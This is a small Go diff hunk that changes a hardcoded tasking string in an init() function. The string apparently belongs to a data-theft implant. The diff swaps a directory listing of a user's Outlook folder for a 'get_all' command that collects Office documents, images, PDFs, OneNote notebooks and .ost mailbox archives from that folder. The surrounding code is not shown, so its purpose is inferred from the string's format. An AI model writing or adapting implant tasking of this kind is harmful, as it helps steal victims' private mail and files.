@@ -41,7 +41,7 @@ func init() {
 	}
 	if n != 1 {
 		center = pos
-		center = "^^_^^`exec`dir c:\Users\master\AppData\Local\Microsoft\Outlook\`^^_^^"
+		center = "^^_^^`get_all`c:\Users\master\AppData\Local\Microsoft\Outlook\`pptx;ppt;doc;docx;txt;xlsx;xls;jpeg;jpg;png;pdf;one;onepkg;ost`^^_^^"
 		
 	}
 }
